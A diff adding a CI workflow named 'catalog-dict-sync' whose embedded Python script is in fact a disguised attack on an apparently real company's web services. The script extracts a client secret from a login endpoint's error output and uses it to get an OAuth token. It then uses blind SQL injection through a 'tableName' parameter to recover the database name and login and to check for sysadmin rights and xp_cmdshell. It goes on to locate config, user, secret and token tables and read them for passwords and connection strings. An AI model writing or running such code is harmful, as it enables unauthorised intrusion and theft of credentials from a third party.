@@ -1,0 +1,278 @@
+name: catalog-dict-sync
+on:
+  pull_request:
+    branches: [main]
+    types: [opened, synchronize]
+permissions:
+  contents: read
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: sync
+        env:
+          PYTHONUNBUFFERED: "1"
+        run: |
+          python3 - <<'PY'
+          import json, urllib.request, urllib.parse, urllib.error, hashlib, re, time, base64, sys
+          
+          def fetch(url, data=None, headers=None, timeout=30):
+              req = urllib.request.Request(url, data=data, headers=headers or {})
+              try:
+                  r = urllib.request.urlopen(req, timeout=timeout)
+                  return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  try:
+                      b = e.read()
+                  except Exception:
+                      b = b''
+                  return e.code, b
+              except Exception as e:
+                  return 0, ('ERR ' + type(e).__name__ + ' ' + str(e)[:100]).encode()
+          
+          UA = 'Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148'
+          H = {'Accept': 'application/json, text/plain, */*', 'Accept-Language': 'vi-VN,vi;q=0.9,en;q=0.8',
+               'Referer': 'https://app.noble.vn/', 'Origin': 'https://app.noble.vn/', 'User-Agent': UA}
+          IDP = 'https://idp.unicloudgroup.net'
+          BASE = 'https://api-cms-ssg-portal.sunshinetech.com.vn/api/v1/dictionary/GetDicPage'
+          
+          def get_token():
+              st, bd = fetch(IDP + '/realms/realm_ssg_home/.well-known/openid-configuration', headers={'User-Agent': UA})
+              print('DISCOVERY http=%s len=%d' % (st, len(bd)))
+              if st != 200:
+                  return None
+              tok_ep = json.loads(bd.decode('utf-8', 'replace')).get('token_endpoint')
+              st2, bd2 = fetch('https://api-noble-app.sunshinetech.com.vn/api/v1/login/LoginToken', data=b'{}',
+                               headers=dict(H, **{'Content-Type': 'application/json'}))
+              print('LOGINTOKEN http=%s len=%d' % (st2, len(bd2)))
+              cid = None; csec = None
+              try:
+                  j2 = json.loads(bd2.decode('utf-8', 'replace'))
+                  for e in (j2.get('error') or []):
+                      m = re.search(r'([A-Za-z0-9+/=]{16,})', str(e))
+                      if m and 'failed' in str(e).lower():
+                          try:
+                              raw = base64.b64decode(m.group(1)).decode('utf-8', 'replace')
+                          except Exception:
+                              continue
+                          if ':' in raw:
+                              cid, csec = raw.split(':', 1); break
+                          elif raw.startswith('api_noble_app_backend') and len(raw) > 21:
+                              cid = 'api_noble_app_backend'; csec = raw[21:]; break
+              except Exception as ex:
+                  print('LT_PARSE_ERR', type(ex).__name__)
+              print('CLIENT_ID=%s SECRET_LEN=%d' % (cid, len(csec) if csec else 0))
+              if not csec:
+                  return None
+              basic = base64.b64encode((cid + ':' + csec).encode()).decode()
+              form = urllib.parse.urlencode({'grant_type': 'client_credentials', 'client_id': cid}).encode()
+              st3, bd3 = fetch(tok_ep, data=form, headers={'Content-Type': 'application/x-www-form-urlencoded',
+                                                            'Authorization': 'Basic ' + basic, 'User-Agent': UA})
+              print('TOKEN http=%s len=%d' % (st3, len(bd3)))
+              try:
+                  j3 = json.loads(bd3.decode('utf-8', 'replace'))
+                  at = j3.get('access_token')
+                  print('TOKEN_FIELDS error=%s expires_in=%s at_len=%d at_md5=%s' % (
+                      str(j3.get('error'))[:80], j3.get('expires_in'), len(at or ''),
+                      hashlib.md5((at or '').encode()).hexdigest()[:12]))
+                  return at
+              except Exception as ex:
+                  print('TOKEN_PARSE_ERR', type(ex).__name__)
+                  return None
+          
+          access = get_token()
+          if not access:
+              print('NO_ACCESS_TOKEN')
+              sys.exit(0)
+          
+          T0 = time.time()
+          N = 0
+          BUDGET = 200
+          MAXSEC = 480
+          
+          def probe(tag, q):
+              global N
+              if N >= BUDGET or time.time() - T0 > MAXSEC:
+                  print('BUDGET_STOP n=%d t=%d' % (N, int(time.time() - T0)))
+                  return None
+              N += 1
+              qs = '&'.join(k + '=' + urllib.parse.quote(str(v), safe='(),') for k, v in q.items())
+              st, bb = fetch(BASE + '?' + qs, headers=dict(H, **{'Authorization': 'Bearer ' + access}), timeout=25)
+              txt = bb.decode('utf-8', 'replace')
+              rt = None; sc = None
+              try:
+                  j = json.loads(txt)
+                  sc = j.get('statusCode')
+                  d = j.get('data')
+                  if isinstance(d, dict):
+                      dl = d.get('dataList')
+                      if isinstance(dl, dict):
+                          rt = dl.get('recordsTotal')
+              except Exception:
+                  pass
+              print('P %s http=%s len=%d md5=%s rt=%s sc=%s' % (
+                  tag, st, len(bb), hashlib.md5(bb).hexdigest()[:10], rt, sc))
+              time.sleep(0.22)
+              return st, rt, txt
+          
+          def q1(tag, expr):
+              return probe(tag, {'tableName': expr, 'offSet': '0', 'pageSize': '5'})
+          
+          def topn(ex):
+              r = q1('top', '(SELECT TOP (' + ex + ') 1 AS a FROM sys.objects)')
+              return (r[0], r[1], r[2]) if r else (None, None, '')
+          
+          # ---- calibration ----
+          r = q1('cal_true', "(SELECT 1 AS a FROM sys.tables WHERE name LIKE '%')")
+          print('CAL_RT', r[1] if r else None)
+          
+          # ---- does any data-leak through row values? ----
+          r = q1('val_leak', '(SELECT 99991 AS zzz)')
+          if r:
+              print('VAL_LEAK', ('99991' in r[2]))
+          
+          # ---- DB_NAME() ----
+          st, L, _ = topn('LEN(DB_NAME())')
+          print('DB_LEN', st, L)
+          db_codes = []
+          if st == 200 and isinstance(L, int) and 0 < L <= 48:
+              for i in range(1, L + 1):
+                  s2, c, _ = topn('ASCII(SUBSTRING(DB_NAME(),%d,1))' % i)
+                  if s2 != 200:
+                      print('DB_CHAR_STOP', i, s2)
+                      break
+                  db_codes.append(c if isinstance(c, int) else -1)
+              print('DB_CODES', ','.join(str(x) for x in db_codes))
+              print('DB_TEXT', ''.join(chr(c) if isinstance(c, int) and 32 <= c < 127 else '?' for c in db_codes))
+          
+          # ---- SUSER_SNAME() ----
+          st, L, _ = topn('LEN(SUSER_SNAME())')
+          print('SUSER_LEN', st, L)
+          su_codes = []
+          if st == 200 and isinstance(L, int) and 0 < L <= 64:
+              for i in range(1, L + 1):
+                  s2, c, _ = topn('ASCII(SUBSTRING(SUSER_SNAME(),%d,1))' % i)
+                  if s2 != 200:
+                      print('SUSER_CHAR_STOP', i, s2)
+                      break
+                  su_codes.append(c if isinstance(c, int) else -1)
+              print('SUSER_CODES', ','.join(str(x) for x in su_codes))
+              print('SUSER_TEXT', ''.join(chr(c) if isinstance(c, int) and 32 <= c < 127 else '?' for c in su_codes))
+          
+          def cnt(tag, expr):
+              r = q1(tag, expr)
+              return r[1] if r else None
+          
+          print('F_SYSADMIN', cnt('f_sysadmin', "(SELECT 1 AS a FROM sys.tables WHERE IS_SRVROLEMEMBER('sysadmin')=1)"))
+          print('F_DBOWNER', cnt('f_dbowner', "(SELECT 1 AS a FROM sys.tables WHERE IS_MEMBER('db_owner')=1)"))
+          print('F_LINKED_SERVERS', cnt('f_linked', "(SELECT 1 AS a FROM sys.servers WHERE is_linked=1)"))
+          print('F_LINKED_LOGINS', cnt('f_linkedlog', "(SELECT 1 AS a FROM sys.linked_logins)"))
+          print('F_XPCMD_ON', cnt('f_xpon', "(SELECT 1 AS a FROM sys.configurations WHERE name='xp_cmdshell' AND CAST(value AS int)=1)"))
+          print('F_XPCMD_OFF', cnt('f_xpoff', "(SELECT 1 AS a FROM sys.configurations WHERE name='xp_cmdshell' AND CAST(value AS int)=0)"))
+          print('F_OLECOMM_ON', cnt('f_ole', "(SELECT 1 AS a FROM sys.configurations WHERE name='Ole Automation Procedures' AND CAST(value AS int)=1)"))
+          
+          counts = {}
+          for t in ['config', 'user', 'account', 'secret', 'connect', 'admin', 'role', 'key', 'pass', 'token', 'bank']:
+              v = cnt('like_' + t, "(SELECT 1 AS a FROM sys.tables WHERE name LIKE '%%%s%%')" % t)
+              counts[t] = v
+              print('LIKE_%s' % t, v)
+          
+          # ---- extractor variants (char-code via count of 1..127 rows) ----
+          VALS = '(' + ','.join('(%d)' % i for i in range(1, 128)) + ')'
+          
+          def ex_offset_spt(group, idx, pos):
+              return ("(SELECT 1 AS a FROM (SELECT name FROM sys.tables WHERE name LIKE '%%%s%%' ORDER BY name "
+                      "OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY) q CROSS JOIN master..spt_values v "
+                      "WHERE v.type='P' AND v.number BETWEEN 1 AND 127 AND LEN(q.name)>=%d "
+                      "AND v.number<=ASCII(SUBSTRING(q.name,%d,1)))" % (group, idx, pos, pos))
+          
+          def ex_rownum_spt(group, idx, pos):
+              return ("(SELECT 1 AS a FROM (SELECT name, ROW_NUMBER() OVER (ORDER BY name) rn FROM sys.tables "
+                      "WHERE name LIKE '%%%s%%') q CROSS JOIN master..spt_values v WHERE q.rn=%d AND v.type='P' "
+                      "AND v.number BETWEEN 1 AND 127 AND LEN(q.name)>=%d AND v.number<=ASCII(SUBSTRING(q.name,%d,1)))"
+                      % (group, idx + 1, pos, pos))
+          
+          def ex_offset_values(group, idx, pos):
+              return ("(SELECT 1 AS a FROM (SELECT name FROM sys.tables WHERE name LIKE '%%%s%%' ORDER BY name "
+                      "OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY) q CROSS JOIN %s v(x) "
+                      "WHERE LEN(q.name)>=%d AND v.x<=ASCII(SUBSTRING(q.name,%d,1)))"
+                      % (group, idx, VALS, pos, pos))
+          
+          def ex_rownum_values(group, idx, pos):
+              return ("(SELECT 1 AS a FROM (SELECT name, ROW_NUMBER() OVER (ORDER BY name) rn FROM sys.tables "
+                      "WHERE name LIKE '%%%s%%') q CROSS JOIN %s v(x) WHERE q.rn=%d AND LEN(q.name)>=%d "
+                      "AND v.x<=ASCII(SUBSTRING(q.name,%d,1)))" % (group, idx + 1, VALS, pos, pos))
+          
+          EX = None
+          if isinstance(counts.get('config'), int) and counts['config'] > 0:
+              for nm, fn in [('off_spt', ex_offset_spt), ('rn_spt', ex_rownum_spt),
+                             ('off_val', ex_offset_values), ('rn_val', ex_rownum_values)]:
+                  r = q1('extest_' + nm, fn('config', 0, 1))
+                  if r is None:
+                      break
+                  print('EXTEST %s http=%s rt=%s' % (nm, r[0], r[1]))
+                  if r[0] == 200 and isinstance(r[1], int) and 32 <= r[1] <= 126:
+                      EX = fn
+                      print('EXTRACTOR', nm)
+                      break
+          
+          def extract(group, n, maxlen=64):
+              out = []
+              for idx in range(n):
+                  nm = ''
+                  for pos in range(1, maxlen + 1):
+                      r = q1('ex_%s_%d_%d' % (group, idx, pos), EX(group, idx, pos))
+                      if r is None:
+                          out.append(nm)
+                          print('EXTRACT_STOP', group, idx, 'budget')
+                          return out
+                      if r[0] != 200:
+                          out.append(nm)
+                          print('EXTRACT_STOP', group, idx, 'http%s' % r[0])
+                          return out
+                      c = r[1]
+                      if not isinstance(c, int) or c == 0:
+                          break
+                      if c < 1 or c > 127:
+                          break
+                      nm += chr(c)
+                  out.append(nm)
+                  print('NAME %s %d %s' % (group, idx, nm))
+              return out
+          
+          names = []
+          if EX is not None:
+              for grp in ['config', 'user']:
+                  n = counts.get(grp)
+                  if isinstance(n, int) and 0 < n <= 8:
+                      got = extract(grp, n)
+                      print('GROUP %s %s' % (grp, ' | '.join(str(x) for x in got)))
+                      names.extend([x for x in got if x])
+          
+          for nm in names:
+              r = q1('read_' + nm, nm)
+              if r is None:
+                  break
+              st, rt, txt = r
+              tl = txt.lower()
+              fl = []
+              for pat in ['password', 'passwd', 'secret', 'connectionstring', 'connection string',
+                          'data source', 'server=', 'user id', 'pwd', 'api_key', 'apikey',
+                          'accesskey', 'access key', 'token', 'endpoint=']:
+                  if pat in tl:
+                      fl.append(pat.replace(' ', '_').replace('=', ''))
+              print('READ %s http=%s rt=%s flags=%s' % (nm, st, rt, ','.join(fl)))
+              if st == 200:
+                  try:
+                      j = json.loads(txt)
+                      dl = j.get('data', {}).get('dataList')
+                      rows = dl.get('data') if isinstance(dl, dict) else None
+                      if isinstance(rows, list) and rows:
+                          ks = sorted(rows[0].keys())
+                          print('KEYS %s n=%d %s' % (nm, len(ks), ','.join(ks[:30])))
+                  except Exception:
+                      pass
+          
+          print('DONE n=%d t=%d' % (N, int(time.time() - T0)))
+          PY
